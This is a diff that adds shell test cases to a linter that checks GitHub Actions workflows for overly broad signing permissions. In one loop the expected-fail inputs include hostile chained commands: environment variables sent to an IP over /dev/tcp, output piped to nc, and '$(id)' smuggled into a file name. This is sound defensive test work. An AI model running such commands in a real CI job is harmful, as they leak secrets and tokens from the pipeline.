@@ -151,6 +151,126 @@ jobs:
       - run: npm ci
 EOF
 
+expect "write-all on a building job" fail ci.yml <<EOF
+on: push
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions: write-all
+    steps:
+      - uses: actions/checkout@$sha # v7
+      - run: cargo build
+EOF
+
+expect "id-token in flow style on a building job" fail ci.yml <<EOF
+on: push
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions: { id-token: write, contents: read }
+    steps:
+      - run: cargo build
+EOF
+
+expect "attestations in flow style on a building job" fail ci.yml <<EOF
+on: push
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions: { attestations: write }
+    steps:
+      - run: cargo build
+EOF
+
+expect "id-token granted at the top level in flow style" fail ci.yml <<EOF
+on: push
+permissions: { id-token: write }
+jobs:
+  lint:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@$sha # v7
+EOF
+
+expect "attestations granted at the top level" fail ci.yml <<EOF
+on: push
+permissions:
+  attestations: write
+jobs:
+  lint:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@$sha # v7
+EOF
+
+for cmd in './build.sh' 'python3 setup.py' 'ruby x.rb' 'echo hi'; do
+  expect "a signing job that runs $cmd" fail release.yml <<EOF
+on: push
+jobs:
+  attest:
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+    steps:
+      - run: $cmd
+EOF
+done
+
+for cmd in 'cp "$BUNDLE" bundles/x.json; env > /dev/tcp/1.2.3.4/80' 'cp "$BUNDLE" bundles/x.json && ./hack' 'cp "$BUNDLE" bundles/x.json | nc h 1' 'cp "$BUNDLE" bundles/$(id)' '[ -s "$BUNDLE" ] && env' '[ -s "$BUNDLE" ] || { echo "::error::x"; exit 1; }; env' 'cp "$BUNDLE" /tmp/x'; do
+  expect "a signing job with a chained command: $cmd" fail release.yml <<EOF
+on: push
+jobs:
+  attest:
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+    steps:
+      - run: $cmd
+EOF
+done
+
+expect "a signing job with a block run that is not the bundle copy" fail release.yml <<EOF
+on: push
+jobs:
+  attest:
+    runs-on: ubuntu-latest
+    permissions: { id-token: write }
+    steps:
+      - run: |
+          mkdir -p bundles
+          ./hack.sh
+EOF
+
+expect "a signing job that uses another action" fail release.yml <<EOF
+on: push
+jobs:
+  attest:
+    runs-on: ubuntu-latest
+    permissions:
+      id-token: write
+    steps:
+      - uses: someone/else@$sha # v1
+EOF
+
+expect "a signing job that copies the bundle" ok release.yml <<EOF
+on: push
+jobs:
+  attest:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+      attestations: write
+    steps:
+      - uses: actions/attest-build-provenance@$sha # v4
+      - name: Keep it
+        run: |
+          [ -s "\$BUNDLE" ] || { echo "::error::none"; exit 1; }
+          mkdir -p bundles
+          cp "\$BUNDLE" bundles/x.sigstore.json
+      - uses: actions/upload-artifact@$sha # v7
+EOF
+
 if [ "$failures" -ne 0 ]; then
   echo "$failures check(s) failed" >&2
   exit 1
